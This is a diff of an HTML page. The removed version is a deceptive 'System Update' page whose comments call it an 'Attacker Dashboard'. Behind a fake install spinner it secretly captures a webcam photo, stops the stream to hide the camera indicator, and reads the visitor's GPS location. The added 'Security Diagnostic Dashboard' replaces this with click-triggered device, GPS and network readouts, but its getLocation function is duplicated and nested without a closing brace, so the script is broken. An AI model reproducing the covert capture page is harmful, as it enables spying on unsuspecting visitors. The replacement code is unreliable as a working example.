@@ -1,108 +1,230 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>System Update</title>
-    <style>
-        body { margin: 0; background: #000; overflow: hidden; font-family: sans-serif; }
-        /* Hidden video element for capturing */
-        #videoElement { display: none; }
-        /* Canvas to draw the image */
-        #canvas { display: none; }
-        /* Fake UI to trick user */
-        .loader { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #fff; z-index: 999; display: flex; justify-content: center; align-items: center; color: #333; font-size: 20px; }
-        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #333; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; margin-right: 10px; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        
-        /* Dashboard styles (Hidden initially) */
-        #dashboard { display: none; padding: 10px; color: #0f0; background: #0d0d0d; height: 100vh; box-sizing: border-box; }
-        .log { font-family: monospace; font-size: 12px; color: #ccc; margin-bottom: 5px; }
-        img { max-width: 100%; border: 1px solid #0f0; margin-top: 10px; }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="theme-color" content="#0d0d0d">
+<title>Security Diagnostic Dashboard</title>
+
+<style>
+* {
+  box-sizing: border-box;
+}
+
+body {
+  background: #0d0d0d;
+  color: #00ff00;
+  font-family: "Courier New", monospace;
+  padding: 20px;
+  margin: 0;
+}
+
+.container {
+  max-width: 520px;
+  margin: auto;
+}
+
+h2 {
+  text-align: center;
+  border-bottom: 1px solid #00ff00;
+  padding-bottom: 12px;
+}
+
+.status {
+  text-align: center;
+  color: yellow;
+  margin: 15px 0;
+}
+
+button {
+  background: #00ff00;
+  color: #000;
+  border: none;
+  padding: 13px;
+  font-weight: bold;
+  cursor: pointer;
+  width: 100%;
+  margin-top: 10px;
+}
+
+.log-box {
+  border: 1px solid #00ff00;
+  padding: 15px;
+  height: 350px;
+  overflow-y: auto;
+  background: #000;
+  margin-top: 15px;
+  font-size: 14px;
+  line-height: 1.6;
+  overflow-wrap: anywhere;
+}
+
+a {
+  color: cyan;
+}
+
+</style>
 </head>
+
 <body>
 
-    <!-- Fake Loading Screen -->
-    <div class="loader" id="loader">
-        <div class="spinner"></div> Installing Updates...
-    </div>
+<div class="container">
 
-    <!-- Hidden Elements -->
-    <video id="videoElement" autoplay playsinline></video>
-    <canvas id="canvas"></canvas>
+<h2>SECURITY DIAGNOSTIC DASHBOARD</h2>
 
-    <!-- Attacker Dashboard -->
-    <div id="dashboard">
-        <h3>📡 Target Data</h3>
-        <div id="logs"></div>
-        <img id="capturedPhoto" src="" alt="Target Photo">
-        <button onclick="location.reload()" style="margin-top:20px; padding:10px; background:#0f0; border:none;">Refresh</button>
-    </div>
+<div class="status" id="status">
+Waiting for user action...
+</div>
 
-    <script>
-        const video = document.getElementById('videoElement');
-        const canvas = document.getElementById('canvas');
-        const loader = document.getElementById('loader');
-        const dashboard = document.getElementById('dashboard');
-        const logs = document.getElementById('logs');
-        const photoImg = document.getElementById('capturedPhoto');
+<button id="deviceBtn">DEVICE INFORMATION</button>
+<button id="gpsBtn">REQUEST GPS LOCATION</button>
+<button id="networkBtn">NETWORK DIAGNOSTICS</button>
+<button id="clearBtn">CLEAR LOGS</button>
 
-        function log(msg) {
-            logs.innerHTML += `<div class="log">> ${msg}</div>`;
-        }
+<div class="log-box" id="logs" aria-live="polite">
+&gt; Dashboard ready.
+&gt; Camera functionality disabled.
+&gt; Waiting for user action.
+</div>
 
-        async function startStealth() {
-            try {
-                // 1. Try to get Camera (Front Facing)
-                const stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } }, 
-                    audio: false 
-                });
-                
-                video.srcObject = stream;
-                
-                // Wait for video to be ready
-                await new Promise(resolve => video.onloadedmetadata = resolve);
-                
-                // Capture Image immediately
-                canvas.width = video.videoWidth;
-                canvas.height = video.videoHeight;
-                const ctx = canvas.getContext('2d');
-                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                
-                // Convert to Base64
-                const dataUrl = canvas.toDataURL('image/jpeg', 0.7); // 0.7 quality to save space
-                const base64Image = dataUrl.split(',')[1];
-                
-                // Show in dashboard
-                photoImg.src = `data:image/jpeg;base64,${base64Image}`;
-                log("[CAM] Image Captured Successfully!");
+</div>
 
-                // Stop stream to hide indicator
-                stream.getTracks().forEach(track => track.stop());
-                log("[SYS] Connection Closed.");
+<script>
+"use strict";
 
-                // Hide Loader and Show Dashboard
-                loader.style.display = 'none';
-                dashboard.style.display = 'block';
-                
-                // Optional: Get Location if not done yet
-                if(navigator.geolocation) {
-                    navigator.geolocation.getCurrentPosition((pos) => {
-                        log(`[GPS] Lat: ${pos.coords.latitude}, Lon: ${pos.coords.longitude}`);
-                        log(`<a href="https://maps.google.com/?q=${pos.coords.latitude},${pos.coords.longitude}" target="_blank">View Map</a>`);
-                    }, () => log("[GPS] Location denied/failed"));
-                }
+const logs = document.getElementById("logs");
+const status = document.getElementById("status");
 
-            } catch (err) {
-                loader.innerHTML = "<p style='color:red'>Failed to access Camera</p>";
-                console.error(err);
-            }
-        }
+function log(message) {
+  const line = document.createElement("div");
+  line.textContent = "> " + String(message);
+  logs.appendChild(line);
+  logs.scrollTop = logs.scrollHeight;
+}
 
-        // Start after a fake delay to look like an update
-        setTimeout(startStealth, 2000);
-    </script>
+function setStatus(message, color = "yellow") {
+  status.textContent = message;
+  status.style.color = color;
+}
+
+// DEVICE INFORMATION
+function deviceInfo() {
+  log("Browser: " + navigator.userAgent);
+  log("Language: " + navigator.language);
+  log("Platform: " + (navigator.userAgentData?.platform ||
+                      navigator.platform || "Unavailable"));
+  log("Online indicator: " + navigator.onLine);
+  log("Screen: " + screen.width + " x " + screen.height);
+  log("Screen pixel ratio: " + window.devicePixelRatio);
+  log("Timezone: " +
+      Intl.DateTimeFormat().resolvedOptions().timeZone);
+  log("Secure HTTPS context: " + window.isSecureContext);
+  log("Camera: Disabled in this dashboard.");
+
+  setStatus("Device information displayed.", "#00ff00");
+}
+
+// GPS LOCATION
+function getLocation() {
+  if (!window.isSecureContext) {
+    log("GPS requires HTTPS or localhost.");
+    setStatus("Secure connection required.", "red");
+    return;
+  }
+
+  if (!navigator.geolocation) {
+    log("Geolocation API is unavailable.");
+    setStatus("GPS unavailable.", "red");
+    return;
+  }
+
+  function getLocation() {
+  if (!window.isSecureContext) {
+    log("GPS requires HTTPS or localhost.");
+    setStatus("Secure connection required.", "red");
+    return;
+  }
+
+  if (!navigator.geolocation) {
+    log("Geolocation API is unavailable.");
+    setStatus("GPS unavailable.", "red");
+    return;
+  }
+
+  setStatus("Waiting for location permission...", "yellow");
+
+  navigator.geolocation.getCurrentPosition(
+    position => {
+      const lat = position.coords.latitude;
+      const lon = position.coords.longitude;
+
+      log("Location permission granted.");
+      log("Latitude: " + lat);
+      log("Longitude: " + lon);
+      log("Accuracy: " + position.coords.accuracy + " meters");
+
+      const link = document.createElement("a");
+      link.href = "https://www.google.com/maps?q=" + encodeURIComponent(lat + "," + lon);
+      link.target = "_blank";
+      link.rel = "noopener noreferrer";
+      link.textContent = "Open location in Google Maps";
+
+      const logsEl = document.getElementById("logs");
+      if (logsEl) {
+        logsEl.appendChild(link);
+        logsEl.appendChild(document.createElement("br"));
+      }
+
+      setStatus("Location received.", "#00ff00");
+    },
+
+    error => {
+      const messages = {
+        1: "Location permission denied.",
+        2: "Location unavailable.",
+        3: "Location request timed out."
+      };
+
+      log(messages[error.code] || "Location error.");
+      setStatus("Location request failed.", "red");
+    },
+
+    {
+      enableHighAccuracy: true,
+      timeout: 15000,
+      maximumAge: 0
+    }
+  );
+}
+
+// NETWORK DIAGNOSTICS
+function networkDiagnostics() {
+  log("Online indicator: " + navigator.onLine);
+  const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+
+  if (conn) {
+    log("Connection type: " + (conn.type || "Unknown"));
+    log("Effective connection: " + (conn.effectiveType || "Unknown"));
+    log("Estimated downlink: " + (conn.downlink ?? "Unknown") + " Mbps");
+    log("Estimated RTT: " + (conn.rtt ?? "Unknown") + " ms");
+  } else {
+    log("Detailed network information unavailable.");
+  }
+
+  setStatus("Network diagnostics completed.", "#00ff00");
+}
+
+// CLEAR LOGS
+function clearLogs() {
+  if (logs) logs.textContent = "Dashboard logs cleared.";
+  setStatus("Ready.", "yellow");
+}
+
+// BUTTON EVENTS
+document.getElementById("deviceBtn")?.addEventListener("click", deviceInfo);
+document.getElementById("gpsBtn")?.addEventListener("click", getLocation);
+document.getElementById("networkBtn")?.addEventListener("click", networkDiagnostics);
+document.getElementById("clearBtn")?.addEventListener("click", clearLogs);
+</script>
 </body>
 </html>
